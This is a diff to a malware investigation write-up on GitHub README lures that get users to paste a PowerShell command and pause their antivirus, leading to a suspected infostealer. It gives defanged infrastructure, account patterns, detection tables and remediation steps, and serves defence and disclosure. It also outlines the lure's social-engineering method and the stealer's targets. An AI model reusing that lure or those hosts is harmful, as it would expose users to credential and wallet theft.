-On 2026-12-11 eight of the fourteen names, the thirteen hosts above and bloodcheats[.]biz, still answered with an address. power-shell[.]cc was on 196.251.107[.]72 and bloodcheats[.]biz on 45.128.234[.]8, and other sites may use those addresses too. By 2026-12-22 pkgsetup[.]cc, quickrun31[.]cc and powershell[.]lat were on hold at their registrars.
+A sibling build from toolget2[.]lol was analysed first by Ethan Kawley (GitHub repository Ethan-Ka/toolget2-malware-analysis, 2026-11-03). Its contract comes from the same wallet, and Kawley reported its server as scheduler[.]echoform32[.]club, which was not verified for this case. Kawley calls the family unconfirmed and treats REVSTEALER as a low-to-medium-confidence lead, noting that a different wallet created the contract in Elastic's report.
 
-### The wallet
+### Accounts
 
-The first build's contract was created by a wallet that has created many similar contracts since 2026-10-08. Only some of them have been tied to a malware build, so it is an inference that all of them serve malware in this way. Four more builds whose contracts came from this wallet are described in [fake-desktop-app-share-links](../fake-desktop-app-share-links/).
+Most of the lure repositories recorded before 2026-12-24 sit on GitHub accounts created in batches in June, August and September 2026. Each account got one placeholder repository and was then left alone. From 2026-10-01 at the latest the accounts began carrying the lure README, either in the placeholder or in a second repository beside it.
 
-### Other hosts
+![two repositories of one github account with the lure in a red box and the date of the older one marked](images/15dca3c967f8.png)
 
-The host scheduler[.]echoform32[.]club is the server Ethan Kawley reported for the sibling build described under Possible family, and it was not verified for this case.
+*Repositories of one lure account\, captured on 2026\-11\-20\. \(1\) The older repository\, last updated on June 10 as the page shows it*
 
-The domain appkit69[.]lol and the addresses 192.162.199[.]246 and 192.162.199[.]249 have the role "host with the same page". Public urlscan.io scans recorded the same main document on them, byte for byte, as on appget29[.]tools, fastpkg64[.]cc, pkgload2[.]tools and quickrun31[.]cc. That match alone does not show that they delivered anything. The same document was recorded on appload19[.]tools, a host of [fake-ai-plugin-clickfix](../fake-ai-plugin-clickfix/), and 192.162.199[.]249 also carried the page of pkgsetup[.]cc.
+The owners of the windows-defender[.]cc lures recorded before 2026-12-24 were all created on one day in June 2026, and the owners of a group of quickrun31[.]cc lures on one day in November 2026. I infer from the creation times that one party created the accounts in batches. The times were checked account by account for only some of the batches.
 
-The domain trust-soft[.]cc has the same role in the list. A public urlscan.io scan of 2026-09-21 recorded the same loader script on it, byte for byte, as on power-shell[.]cc and ps-ps[.]cc, and the scripts it served are described in [encrypted-powershell-kit](../encrypted-powershell-kit/).
-
-### GitHub accounts
-
-Most of the lure repositories recorded before 2026-12-24 sit on GitHub accounts that were created in batches in June, August and September 2026. Each of those accounts got one placeholder repository and was then left alone. From 2026-10-01 at the latest those accounts began carrying the lure README, either in the placeholder itself or in a second repository beside it.
-
-The owners of the windows-defender[.]cc lures recorded before 2026-12-24 were all created on one day in June 2026. The owners of a group of quickrun31[.]cc lures are newer and were all created on one day in November 2026.
-
-![the repositories tab of a lure repo owner with a red box around the lure repo and an older repo below it](images/7bd7d31c4a40.png)
-
-*Repositories tab of the account owning the repo in the first screenshot\, captured on November 20*
-
-I infer from their creation times that one party created the accounts in batches, and those times were checked account by account for only some of the batches.
-
-Accounts like these have also carried a different lure kit on other hosts, so the host in the command, and not the account, shows whose lure a repository holds.
+Accounts like these have also carried a different lure kit on other hosts, so the host in the command shows whose lure a repository holds, and the account does not. Of the repositories added on 2026-12-24, 78 are forks, whose owners may only have copied a lure.
 
 Sets of newly created accounts starred these lures in bursts, so a high star count is no sign of real users.
 
-### Reach
+## Recap
 
-It is not known how many people ran any of these commands. The closest figure is a download counter on GitHub, for the unpacker that the monolit[.]sbs loader is written to fetch. That counter was read on 2026-11-18 and verified at 48 downloads in about 17 hours, for one host only. Stars do not measure readers, because sets of accounts starred some of these lures in bursts, and GitHub shows page views only to people with write access to a repository.
+1. A GitHub README that seems to offer paid software for free asks for one line in PowerShell and suggests pausing the antivirus if the setup is blocked.
+2. The line runs a loader script from a delivery host such as devtools8[.]lol.
+3. The loader downloads a password-protected archive and an unpacker, from toolget2[.]lol in this chain.
+4. The unpacker opens the archive under `%LOCALAPPDATA%` and the program inside starts.
+5. The program, a suspected infostealer, checks for analysis machines and is built to find its server through a stored value, a telegra[.]ph page or a Polygon contract.
+
+The sandbox runs started with the loader script and showed steps 3 and 4. Step 5 comes from the code and the memory dumps.
 
 ## Detection
 
@@ -233,7 +227,7 @@ These rows come from the README text, the public Triage runs and the static read
 
 | Behaviour | Where to look | What it looks like |
 |---|---|---|
-| A README that asks you to paste a PowerShell command | GitHub repositories that offer paid software for free | The command shown under The lure, or the same idea with the alias found by another lookup, the command spelled out, or the host name split in two |
+| A README that asks you to paste a PowerShell command | GitHub repositories that offer paid software for free | One of the forms under The command, with the alias found by a lookup, the command spelled out, or the host name split in two |
 | A README that asks you to lower your protection | The README's troubleshooting section | A request to pause real-time antivirus protection and run the setup again, and on windows-defender[.]cc lures a request for an administrator terminal |
 | Two downloads straight after the loader runs | Process starts and web proxy logs | In the devtools8[.]lol run, curl fetching a password-protected archive and an unpacker from toolget2[.]lol, and in the quickrun31[.]cc and pkgsetup[.]cc runs an archive and an unpacker fetched from the host itself |
 | An archive opened with a password | Folders under `%LOCALAPPDATA%` | In the devtools8[.]lol run, the unpacker, reported to be a stock UnRAR build, writing the archive's contents to a folder there |
@@ -247,7 +241,7 @@ These rows come from the README text, the public Triage runs and the static read
 
 **If you ran the command on Windows**
 
-- Take the computer off the network, and assume that browser logins and cookies, wallet data, password-manager data and the contents of `.ssh`, `.aws`, `.kube` and `.env` may have been taken, since the program read from the devtools8[.]lol chain was built to take them. What the other hosts in this case deliver was not verified.
+- Take the computer off the network, and assume that browser logins and cookies, wallet data, password-manager data and the contents of `.ssh`, `.aws`, `.kube` and `.env` may have been taken. The programs read from the devtools8[.]lol and quickrun31[.]cc chains were built to take them, and what most of the other hosts deliver was not verified.
 - From a different device that you trust, change the passwords saved in the browser and the password manager, and sign out every other session.
 - Move any funds held in a wallet on that computer to a new wallet set up on a clean device.
 - Replace every key and password kept in the `.ssh`, `.aws`, `.kube` and `.env` folders and files on that computer.
@@ -260,32 +254,24 @@ These rows come from the README text, the public Triage runs and the static read
 **For defenders**
 
 - Search DNS, proxy and firewall logs for the hosts in the indicator list, including the delivery hosts whose scripts were never retrieved. A connection to a host with the role "host with the same page" does not by itself show that a computer was infected.
-- Block the specific telegra[.]ph page and watch for calls to the specific Polygon contract, and leave the services themselves open.
+- Block the two telegra[.]ph pages and watch for calls to the two Polygon contracts, and leave the services themselves open.
 - Do not read a quiet sandbox run or a normal exit code as a clean result, because the program checks for analysis machines and, if the static reading is right, exits with code 0 when a check makes it quit.
-- Use the unpacker's hash only together with other signs, since it is reported to be a stock UnRAR build.
 - Report the repositories in the `lure_repo` rows to GitHub, and tell users that a README asking them to paste a PowerShell command and pause their antivirus is a warning sign.
-
-## Background
-
-I found these repositories in November and December 2026 and confirmed them by reading their READMEs and, for some hosts, the scripts and programs they deliver.
-
-Others had written up these lures earlier. The researcher Zero-winter described fake cracked-software repositories with bought stars on 2026-09-04, and a daily trending-repository scanner (wenxiu216/github-scout) printed lure READMEs from this campaign from 2026-10-05.
 
 ## Unknowns
 
-The scripts for ps-ps[.]cc, power-shell[.]cc, powershell[.]lat, git-software[.]cc, windows-defender[.]cc and fastpkg64[.]cc were never retrieved, so what those lures deliver was not verified. The pkgsetup[.]cc program has not been read, so its family is not known, and for the macOS file from appget29[.]tools the family and what it takes afterwards are not known either. The stealer servers meta3[.]grovestack[.]one and log[.]travelvault[.]today were never contacted for either build. The description of the stealer's code shows only what it was built to do, and it was never observed stealing anything. Calling it REVSTEALER is an inference, and whether its contract can be changed was not established.
+It is not known how many people ran any of these commands. The closest figure is the download counter of the unpacker that the monolit[.]sbs loader is written to fetch, which showed 48 downloads in its first 17 hours or so when it was read on 2026-11-18. Researchers fetch these files too, so a download is not a confirmed victim. GitHub shows page views only to people with write access.
 
-The loader's comments are in Russian, and that is not reliable evidence of who wrote it. The 48 downloads of the unpacker release are not confirmed victims. It is not known whether the accounts were made for this campaign and shelved, or made by someone else and acquired later. None of the accounts that starred the lures is named here, because it is unclear who controls them. Nothing in this case is attributed to a person or group.
+It was not established whether the contract can be changed. The family of the pkgsetup[.]cc program is not known, and neither is the family of the macOS file or what it takes after the password prompt.
+
+The loader's comments are in Russian, and that is not reliable evidence of who wrote it. It is not known whether the accounts were made for this campaign and shelved, or made by someone else and acquired later. None of the accounts that starred the lures is named here, because it is unclear who controls them. Nothing in this case is attributed to a person or group.
 
 ## Notes
 
-- The `lure_delivery_domain`, `next_stage_host` and `stealer_c2` rows are hosts, and six delivery hosts (`windows-defender[.]cc`, `power-shell[.]cc`, `powershell[.]lat`, `ps-ps[.]cc`, `git-software[.]cc`, `fastpkg64[.]cc`) come from README text, and their scripts were never retrieved. The power-shell[.]cc command went to Triage on 2026-11-20 and the host returned nothing. `bloodcheats[.]biz` was linked outside a command, and while its front page with Download buttons loaded, no archive or program file was requested, and nothing was retrieved from it.
-- The `lure_repo` rows are the GitHub repositories carrying the lure. The online column of the table under Delivery hosts gives their last known status as of 2026-11-30, and `indicators.csv` has the latest one for every row that was checked again since. They are evidence and a takedown list, and they say nothing about who owns the accounts.
+- The `lure_repo` rows are the GitHub repositories carrying the lure, and `indicators.csv` has the latest status for every row that was checked again after 2026-11-30. They are evidence and a takedown list, and they say nothing about who owns the accounts.
 - The `lure_commit_author` rows give the author address on the earliest commit that added the lure command. If the account was taken over, the address belongs to the victim. These rows do not show who runs the lures and they are not a list of malicious senders.
-- The `dead_drop` and `resolver_contract` rows are a page on a public publishing service and a contract on a public blockchain. Block the specific page or watch for the specific call, and leave the services themselves open.
 - The `deployer_wallet` row has kit scope, and the wallet may belong to one operator or to a service used by many.
-- The `third_party_c2` row was reported by another researcher, who is credited for it, and it was not re-derived here.
-- The `same_page_host` rows are two domains and two addresses, and they rest only on the page match described under Infrastructure.
+- The `third_party_c2` row, scheduler[.]echoform32[.]club, was reported by Ethan Kawley and was not re-derived here.
 
 ## Indicators
 
